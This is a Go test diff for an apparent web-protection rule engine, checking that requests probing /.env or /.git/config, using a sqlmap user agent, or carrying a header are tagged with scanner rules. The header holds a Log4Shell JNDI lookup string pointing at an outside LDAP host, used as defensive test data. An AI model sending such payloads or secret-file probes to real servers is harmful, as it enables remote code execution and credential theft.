@@ -371,3 +371,38 @@ func TestAIBotNameAndOperatorFields(t *testing.T) {
 		})
 	}
 }
+
+// torii.scanner is the first rule of package scanner the request matches. It needs no setting
+// of the site.
+func TestScannerField(t *testing.T) {
+	headers := http.Header{}
+	headers.Set("X-Api-Version", "${jndi:ldap://203.0.113.9/a}")
+	for _, tt := range []struct {
+		name string
+		req  request.UserRequest
+		expr string
+		want bool
+	}{
+		{"rule", request.UserRequest{Uri: "/api/.env"}, `torii.scanner eq "secrets.env"`, true},
+		{"another rule", request.UserRequest{Uri: "/.git/config"}, `torii.scanner eq "secrets.env"`, false},
+		{"group", request.UserRequest{Uri: "/.git/config"}, `torii.scanner wildcard "secrets.*"`, true},
+		{"set", request.UserRequest{Uri: "/", UserAgent: "sqlmap/1.7"}, `torii.scanner in {"tools.attack" "tools.survey"}`, true},
+		{"header", request.UserRequest{Uri: "/", Headers: headers}, `torii.scanner eq "exploits.log4shell"`, true},
+		{"first of several", request.UserRequest{Uri: "/.env", UserAgent: "sqlmap/1.7"}, `torii.scanner eq "secrets.env"`, true},
+		{"any", request.UserRequest{Uri: "/.env"}, `torii.scanner ne ""`, true},
+		{"none", request.UserRequest{Uri: "/", UserAgent: "curl/8.5.0"}, `torii.scanner ne ""`, false},
+		{"none is empty", request.UserRequest{Uri: "/"}, `torii.scanner eq ""`, true},
+		{"read twice", request.UserRequest{Uri: "/x.php"}, `torii.scanner ne "" and torii.scanner eq "stack.php"`, true},
+	} {
+		prog, err := Compile(tt.expr, nil)
+		if err != nil {
+			t.Fatalf("%s: %v", tt.expr, err)
+		}
+		if got := prog.Eval(NewContext(&tt.req, nil)); got != tt.want {
+			t.Errorf("%s: %s = %v, want %v", tt.name, tt.expr, got, tt.want)
+		}
+	}
+	if _, err := Compile(`torii.scanner.secrets eq "x"`, nil); err == nil {
+		t.Error("a field that does not exist is accepted")
+	}
+}
